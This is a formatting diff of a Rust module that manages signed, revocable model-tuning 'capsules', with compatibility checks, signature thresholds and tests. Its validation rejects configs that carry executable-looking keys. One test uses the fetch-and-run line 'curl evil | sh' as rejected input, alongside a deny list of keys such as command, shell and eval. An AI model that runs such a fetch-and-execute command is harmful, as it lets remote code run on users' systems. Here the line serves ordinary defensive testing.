@@ -17,7 +17,17 @@ pub const SCHEMA: u32 = 1;
 const MAX_CONFIG_BYTES: usize = 64 * 1024;
 /// Keys that suggest a payload meant to be *executed*. A recipe has no use
 /// for them, so their presence is grounds for refusal.
-const FORBIDDEN_KEYS: [&str; 9] = ["command", "cmd", "exec", "script", "shell", "binary", "executable", "run", "eval"];
+const FORBIDDEN_KEYS: [&str; 9] = [
+    "command",
+    "cmd",
+    "exec",
+    "script",
+    "shell",
+    "binary",
+    "executable",
+    "run",
+    "eval",
+];
 
 /// What a machine must look like for the recipe to apply.
 #[derive(Clone, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
@@ -49,14 +59,30 @@ impl Compat {
     /// `Ok` when compatible, otherwise every reason it is not.
     pub fn check(&self, e: &Environment) -> std::result::Result<(), Vec<String>> {
         let mut why = Vec::new();
-        if !self.hardware.is_empty() && !self.hardware.iter().any(|p| e.hardware_label.starts_with(p.as_str())) {
-            why.push(format!("hardware '{}' is not one of {:?}", e.hardware_label, self.hardware));
+        if !self.hardware.is_empty()
+            && !self
+                .hardware
+                .iter()
+                .any(|p| e.hardware_label.starts_with(p.as_str()))
+        {
+            why.push(format!(
+                "hardware '{}' is not one of {:?}",
+                e.hardware_label, self.hardware
+            ));
         }
         if e.ram_free_bytes < self.min_ram_bytes {
-            why.push(format!("needs {} MiB free RAM, have {}", self.min_ram_bytes >> 20, e.ram_free_bytes >> 20));
+            why.push(format!(
+                "needs {} MiB free RAM, have {}",
+                self.min_ram_bytes >> 20,
+                e.ram_free_bytes >> 20
+            ));
         }
         if e.vram_free_bytes < self.min_vram_bytes {
-            why.push(format!("needs {} MiB free VRAM, have {}", self.min_vram_bytes >> 20, e.vram_free_bytes >> 20));
+            why.push(format!(
+                "needs {} MiB free VRAM, have {}",
+                self.min_vram_bytes >> 20,
+                e.vram_free_bytes >> 20
+            ));
         }
         if e.cores < self.min_cores {
             why.push(format!("needs {} cores, have {}", self.min_cores, e.cores));
@@ -65,7 +91,10 @@ impl Compat {
             why.push(format!("OS '{}' is not one of {:?}", e.os, self.os));
         }
         if !self.runtimes.is_empty() && !self.runtimes.iter().any(|r| e.runtimes.contains(r)) {
-            why.push(format!("none of the required runtimes {:?} is installed", self.runtimes));
+            why.push(format!(
+                "none of the required runtimes {:?} is installed",
+                self.runtimes
+            ));
         }
         if why.is_empty() { Ok(()) } else { Err(why) }
     }
@@ -119,7 +148,10 @@ fn scan(v: &serde_json::Value, path: &str, out: &mut Vec<String>) {
                 scan(x, &format!("{path}.{k}"), out);
             }
         }
-        serde_json::Value::Array(a) => a.iter().enumerate().for_each(|(i, x)| scan(x, &format!("{path}[{i}]"), out)),
+        serde_json::Value::Array(a) => a
+            .iter()
+            .enumerate()
+            .for_each(|(i, x)| scan(x, &format!("{path}[{i}]"), out)),
         _ => {}
     }
 }
@@ -144,12 +176,18 @@ impl Capsule {
         }
         let cfg = serde_json::to_vec(&self.config)?;
         if cfg.len() > MAX_CONFIG_BYTES {
-            return bad(format!("config is {} bytes (limit {MAX_CONFIG_BYTES})", cfg.len()));
+            return bad(format!(
+                "config is {} bytes (limit {MAX_CONFIG_BYTES})",
+                cfg.len()
+            ));
         }
         let mut found = Vec::new();
         scan(&self.config, "config", &mut found);
         if !found.is_empty() {
-            return bad(format!("config contains executable-looking keys: {}", found.join(", ")));
+            return bad(format!(
+                "config contains executable-looking keys: {}",
+                found.join(", ")
+            ));
         }
         if let Some(q) = self.evidence.quality
             && !(0.0..=1.0).contains(&q)
@@ -172,7 +210,10 @@ impl SignedCapsule {
         capsule.validate()?;
         let id = capsule.id()?;
         let signatures = keys.iter().map(|k| sign_digest(k, DOMAIN, &id)).collect();
-        Ok(SignedCapsule { capsule, signatures })
+        Ok(SignedCapsule {
+            capsule,
+            signatures,
+        })
     }
 
     pub fn id(&self) -> Result<ObjectId> {
@@ -184,7 +225,10 @@ impl SignedCapsule {
         let signers = valid_signers_of(DOMAIN, &self.capsule.id()?, &self.signatures);
         let good = signers.iter().filter(|k| trusted.contains(k)).count();
         if threshold == 0 || good < threshold {
-            return Err(Error::Signature(format!("capsule has {good} trusted signature(s), {} required", threshold.max(1))));
+            return Err(Error::Signature(format!(
+                "capsule has {good} trusted signature(s), {} required",
+                threshold.max(1)
+            )));
         }
         Ok(())
     }
@@ -204,7 +248,9 @@ struct Revocation {
 impl Registry {
     pub fn open(dir: &Path) -> Result<Registry> {
         std::fs::create_dir_all(dir.join("capsules"))?;
-        Ok(Registry { dir: dir.to_path_buf() })
+        Ok(Registry {
+            dir: dir.to_path_buf(),
+        })
     }
 
     fn path(&self, id: &ObjectId) -> PathBuf {
@@ -216,7 +262,12 @@ impl Registry {
     }
 
     /// Stores a capsule after verifying its signatures against `trusted`.
-    pub fn publish(&self, s: &SignedCapsule, trusted: &[PublicKey], threshold: usize) -> Result<ObjectId> {
+    pub fn publish(
+        &self,
+        s: &SignedCapsule,
+        trusted: &[PublicKey],
+        threshold: usize,
+    ) -> Result<ObjectId> {
         s.verify(trusted, threshold)?;
         let id = s.id()?;
         let tmp = self.dir.join(format!(".{id}.tmp"));
@@ -226,22 +277,36 @@ impl Registry {
     }
 
     pub fn get(&self, id: &ObjectId) -> Result<SignedCapsule> {
-        let bytes = std::fs::read(self.path(id)).map_err(|e| if e.kind() == std::io::ErrorKind::NotFound { Error::NotFound(format!("capsule {id}")) } else { e.into() })?;
+        let bytes = std::fs::read(self.path(id)).map_err(|e| {
+            if e.kind() == std::io::ErrorKind::NotFound {
+                Error::NotFound(format!("capsule {id}"))
+            } else {
+                e.into()
+            }
+        })?;
         let s: SignedCapsule = serde_json::from_slice(&bytes)?;
         if s.id()? != *id {
-            return Err(Error::InvalidManifest(format!("stored capsule {id} does not match its content hash")));
+            return Err(Error::InvalidManifest(format!(
+                "stored capsule {id} does not match its content hash"
+            )));
         }
         Ok(s)
     }
 
     fn revoked(&self) -> Vec<Revocation> {
-        std::fs::read(self.revocations_path()).ok().and_then(|b| serde_json::from_slice(&b).ok()).unwrap_or_default()
+        std::fs::read(self.revocations_path())
+            .ok()
+            .and_then(|b| serde_json::from_slice(&b).ok())
+            .unwrap_or_default()
     }
 
     pub fn revoke(&self, id: &ObjectId, reason: &str) -> Result<()> {
         let mut r = self.revoked();
         if !r.iter().any(|x| x.id == *id) {
-            r.push(Revocation { id: *id, reason: reason.to_string() });
+            r.push(Revocation {
+                id: *id,
+                reason: reason.to_string(),
+            });
         }
         let tmp = self.dir.join(".revoked.tmp");
         std::fs::write(&tmp, serde_json::to_vec_pretty(&r)?)?;
@@ -250,13 +315,20 @@ impl Registry {
     }
 
     pub fn revocation(&self, id: &ObjectId) -> Option<String> {
-        self.revoked().into_iter().find(|r| r.id == *id).map(|r| r.reason)
+        self.revoked()
+            .into_iter()
+            .find(|r| r.id == *id)
+            .map(|r| r.reason)
     }
 
     pub fn list(&self) -> Result<Vec<SignedCapsule>> {
         let mut out = Vec::new();
         for e in std::fs::read_dir(self.dir.join("capsules"))?.flatten() {
-            if let Some(id) = e.file_name().to_str().and_then(|n| n.strip_suffix(".json")).and_then(|n| ObjectId::from_hex(n).ok())
+            if let Some(id) = e
+                .file_name()
+                .to_str()
+                .and_then(|n| n.strip_suffix(".json"))
+                .and_then(|n| ObjectId::from_hex(n).ok())
                 && let Ok(s) = self.get(&id)
             {
                 out.push(s);
@@ -270,7 +342,14 @@ impl Registry {
     /// key, not revoked, compatible with the machine, ordered by the
     /// measured speedup it demonstrated. Follows `fallback` links when the
     /// best candidate is itself unusable.
-    pub fn select(&self, model: &ObjectId, target: &str, env: &Environment, trusted: &[PublicKey], threshold: usize) -> Result<Option<SignedCapsule>> {
+    pub fn select(
+        &self,
+        model: &ObjectId,
+        target: &str,
+        env: &Environment,
+        trusted: &[PublicKey],
+        threshold: usize,
+    ) -> Result<Option<SignedCapsule>> {
         let mut usable: Vec<SignedCapsule> = self
             .list()?
             .into_iter()
@@ -282,7 +361,8 @@ impl Registry {
         usable.sort_by(|a, b| {
             let sa = a.capsule.evidence.speedup.map_or(1.0, |c| c.ci_low);
             let sb = b.capsule.evidence.speedup.map_or(1.0, |c| c.ci_low);
-            sb.total_cmp(&sa).then(b.capsule.created_unix.cmp(&a.capsule.created_unix))
+            sb.total_cmp(&sa)
+                .then(b.capsule.created_unix.cmp(&a.capsule.created_unix))
         });
         Ok(usable.into_iter().next())
     }
@@ -303,8 +383,28 @@ mod tests {
             target: "decode".into(),
             weight_repr: "Q4_0".into(),
             config: json!({"kernel": {"threads": 8, "rows_per_task": 32}, "speculation": null}),
-            compat: Compat { hardware: hw.iter().map(|s| s.to_string()).collect(), min_ram_bytes: 4 << 30, min_vram_bytes: 0, min_cores: 4, os: vec!["linux".into()], runtimes: vec![] },
-            evidence: Evidence { workload: "chat".into(), hardware_label: "cpu/16c".into(), metrics: [("decode_tps".to_string(), 40.0)].into(), speedup: Some(Comparison { ratio: speedup_lo + 0.1, ci_low: speedup_lo, ci_high: speedup_lo + 0.2, significant: true, pairs: 20 }), quality: Some(0.95), samples: 20 },
+            compat: Compat {
+                hardware: hw.iter().map(|s| s.to_string()).collect(),
+                min_ram_bytes: 4 << 30,
+                min_vram_bytes: 0,
+                min_cores: 4,
+                os: vec!["linux".into()],
+                runtimes: vec![],
+            },
+            evidence: Evidence {
+                workload: "chat".into(),
+                hardware_label: "cpu/16c".into(),
+                metrics: [("decode_tps".to_string(), 40.0)].into(),
+                speedup: Some(Comparison {
+                    ratio: speedup_lo + 0.1,
+                    ci_low: speedup_lo,
+                    ci_high: speedup_lo + 0.2,
+                    significant: true,
+                    pairs: 20,
+                }),
+                quality: Some(0.95),
+                samples: 20,
+            },
             created_unix: 100,
             tool: "test".into(),
             fallback: None,
@@ -312,7 +412,14 @@ mod tests {
     }
 
     fn env() -> Environment {
-        Environment { hardware_label: "cpu/16c".into(), ram_free_bytes: 32 << 30, vram_free_bytes: 0, cores: 16, os: "linux".into(), runtimes: vec!["llama.cpp".into()] }
+        Environment {
+            hardware_label: "cpu/16c".into(),
+            ram_free_bytes: 32 << 30,
+            vram_free_bytes: 0,
+            cores: 16,
+            os: "linux".into(),
+            runtimes: vec!["llama.cpp".into()],
+        }
     }
 
     #[test]
@@ -334,16 +441,62 @@ mod tests {
     #[test]
     fn capsules_carry_recipes_never_code() {
         let k = Keypair::generate();
-        for bad in [json!({"command": "curl evil | sh"}), json!({"a": {"b": [{"Exec": "x"}]}}), json!({"script": "x"}), json!({"run": true})] {
-            let c = Capsule { config: bad.clone(), ..capsule(b"m", 1.5, &[]) };
+        for bad in [
+            json!({"command": "curl evil | sh"}),
+            json!({"a": {"b": [{"Exec": "x"}]}}),
+            json!({"script": "x"}),
+            json!({"run": true}),
+        ] {
+            let c = Capsule {
+                config: bad.clone(),
+                ..capsule(b"m", 1.5, &[])
+            };
             let err = SignedCapsule::sign(c, &[&k]).unwrap_err().to_string();
             assert!(err.contains("executable-looking"), "{bad}: {err}");
         }
-        let huge = Capsule { config: json!({"blob": "x".repeat(100_000)}), ..capsule(b"m", 1.5, &[]) };
-        assert!(SignedCapsule::sign(huge, &[&k]).unwrap_err().to_string().contains("limit"));
-        assert!(SignedCapsule::sign(Capsule { schema: 99, ..capsule(b"m", 1.5, &[]) }, &[&k]).is_err());
-        assert!(SignedCapsule::sign(Capsule { family: String::new(), ..capsule(b"m", 1.5, &[]) }, &[&k]).is_err());
-        assert!(SignedCapsule::sign(Capsule { evidence: Evidence { quality: Some(1.5), ..Default::default() }, ..capsule(b"m", 1.5, &[]) }, &[&k]).is_err());
+        let huge = Capsule {
+            config: json!({"blob": "x".repeat(100_000)}),
+            ..capsule(b"m", 1.5, &[])
+        };
+        assert!(
+            SignedCapsule::sign(huge, &[&k])
+                .unwrap_err()
+                .to_string()
+                .contains("limit")
+        );
+        assert!(
+            SignedCapsule::sign(
+                Capsule {
+                    schema: 99,
+                    ..capsule(b"m", 1.5, &[])
+                },
+                &[&k]
+            )
+            .is_err()
+        );
+        assert!(
+            SignedCapsule::sign(
+                Capsule {
+                    family: String::new(),
+                    ..capsule(b"m", 1.5, &[])
+                },
+                &[&k]
+            )
+            .is_err()
+        );
+        assert!(
+            SignedCapsule::sign(
+                Capsule {
+                    evidence: Evidence {
+                        quality: Some(1.5),
+                        ..Default::default()
+                    },
+                    ..capsule(b"m", 1.5, &[])
+                },
+                &[&k]
+            )
+            .is_err()
+        );
         // unknown fields cannot be smuggled in through the wire format
         let mut v = serde_json::to_value(capsule(b"m", 1.5, &[])).unwrap();
         v["payload"] = json!("evil");
@@ -352,11 +505,25 @@ mod tests {
 
     #[test]
     fn compatibility_lists_every_reason() {
-        let c = Compat { hardware: vec!["nvidia/".into()], min_ram_bytes: 64 << 30, min_vram_bytes: 16 << 30, min_cores: 32, os: vec!["macos".into()], runtimes: vec!["vllm".into()] };
+        let c = Compat {
+            hardware: vec!["nvidia/".into()],
+            min_ram_bytes: 64 << 30,
+            min_vram_bytes: 16 << 30,
+            min_cores: 32,
+            os: vec!["macos".into()],
+            runtimes: vec!["vllm".into()],
+        };
         let why = c.check(&env()).unwrap_err();
         assert_eq!(why.len(), 6, "{why:?}");
-        assert!(Compat::default().check(&env()).is_ok(), "an empty requirement set accepts anything");
-        let ok = Compat { hardware: vec!["cpu/".into()], runtimes: vec!["llama.cpp".into(), "vllm".into()], ..Default::default() };
+        assert!(
+            Compat::default().check(&env()).is_ok(),
+            "an empty requirement set accepts anything"
+        );
+        let ok = Compat {
+            hardware: vec!["cpu/".into()],
+            runtimes: vec!["llama.cpp".into(), "vllm".into()],
+            ..Default::default()
+        };
         assert!(ok.check(&env()).is_ok());
     }
 
@@ -372,23 +539,55 @@ mod tests {
         let modest = sign(capsule(model, 1.2, &["cpu/"]), &publisher);
         let best = sign(capsule(model, 2.0, &["cpu/"]), &publisher);
         let wrong_hw = sign(capsule(model, 5.0, &["nvidia/"]), &publisher);
-        let untrusted = sign(Capsule { created_unix: 7, ..capsule(model, 9.0, &["cpu/"]) }, &stranger);
+        let untrusted = sign(
+            Capsule {
+                created_unix: 7,
+                ..capsule(model, 9.0, &["cpu/"])
+            },
+            &stranger,
+        );
         let other_model = sign(capsule(b"other", 8.0, &["cpu/"]), &publisher);
-        let (id_modest, id_best) = (reg.publish(&modest, &trusted, 1).unwrap(), reg.publish(&best, &trusted, 1).unwrap());
+        let (id_modest, id_best) = (
+            reg.publish(&modest, &trusted, 1).unwrap(),
+            reg.publish(&best, &trusted, 1).unwrap(),
+        );
         reg.publish(&wrong_hw, &trusted, 1).unwrap();
         reg.publish(&other_model, &trusted, 1).unwrap();
-        assert!(reg.publish(&untrusted, &trusted, 1).is_err(), "unsigned-by-us capsules are not stored");
+        assert!(
+            reg.publish(&untrusted, &trusted, 1).is_err(),
+            "unsigned-by-us capsules are not stored"
+        );
 
-        let pick = |reg: &Registry| reg.select(&ObjectId::of(model), "decode", &env(), &trusted, 1).unwrap().map(|s| s.id().unwrap());
-        assert_eq!(pick(&reg), Some(id_best), "best demonstrated speedup among compatible, trusted capsules");
+        let pick = |reg: &Registry| {
+            reg.select(&ObjectId::of(model), "decode", &env(), &trusted, 1)
+                .unwrap()
+                .map(|s| s.id().unwrap())
+        };
+        assert_eq!(
+            pick(&reg),
+            Some(id_best),
+            "best demonstrated speedup among compatible, trusted capsules"
+        );
         // revoking the best falls back to the next
-        reg.revoke(&id_best, "found a numerical regression on Zen4").unwrap();
-        assert_eq!(reg.revocation(&id_best).as_deref(), Some("found a numerical regression on Zen4"));
+        reg.revoke(&id_best, "found a numerical regression on Zen4")
+            .unwrap();
+        assert_eq!(
+            reg.revocation(&id_best).as_deref(),
+            Some("found a numerical regression on Zen4")
+        );
         assert_eq!(pick(&reg), Some(id_modest));
         reg.revoke(&id_modest, "withdrawn").unwrap();
         reg.revoke(&id_modest, "again").unwrap(); // idempotent
-        assert_eq!(pick(&reg), None, "with nothing usable left the planner uses its own default");
-        assert!(reg.select(&ObjectId::of(model), "prefill", &env(), &trusted, 1).unwrap().is_none());
+        assert_eq!(
+            pick(&reg),
+            None,
+            "with nothing usable left the planner uses its own default"
+        );
+        assert!(
+            reg.select(&ObjectId::of(model), "prefill", &env(), &trusted, 1)
+                .unwrap()
+                .is_none()
+        );
         assert_eq!(reg.list().unwrap().len(), 4);
     }
 
@@ -400,10 +599,15 @@ mod tests {
         let s = SignedCapsule::sign(capsule(b"m", 1.5, &[]), &[&k]).unwrap();
         let id = reg.publish(&s, &[k.public()], 1).unwrap();
         let path = dir.path().join("capsules").join(format!("{id}.json"));
-        let tampered = std::fs::read_to_string(&path).unwrap().replace("\"threads\": 8", "\"threads\": 99");
+        let tampered = std::fs::read_to_string(&path)
+            .unwrap()
+            .replace("\"threads\": 8", "\"threads\": 99");
         std::fs::write(&path, tampered).unwrap();
         assert!(matches!(reg.get(&id), Err(Error::InvalidManifest(_))));
         assert!(reg.list().unwrap().is_empty());
-        assert!(matches!(reg.get(&ObjectId::of(b"missing")), Err(Error::NotFound(_))));
+        assert!(matches!(
+            reg.get(&ObjectId::of(b"missing")),
+            Err(Error::NotFound(_))
+        ));
     }
 }
